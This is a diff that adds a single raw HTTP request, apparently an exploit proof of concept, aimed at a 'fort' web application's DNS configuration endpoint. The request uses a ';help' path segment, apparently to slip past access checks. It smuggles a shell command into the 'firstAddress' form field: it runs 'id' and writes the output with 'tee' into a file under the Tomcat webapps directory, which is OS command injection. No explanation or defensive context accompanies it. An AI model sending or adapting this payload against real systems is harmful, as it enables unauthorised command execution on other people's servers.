@@ -1,0 +1,10 @@
+POST /fort/system;help/netConfig/add_DNS HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 114
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
+Accept-Encoding: gzip, deflate, br
+Accept: */*
+Connection: keep-alive
+
+firstAddress=%3Bid%20%7C%20tee%20/usr/local/tomcat/webapps/fort/trust/version/hello1.txt%3B&prepareAddress=8.8.8.8
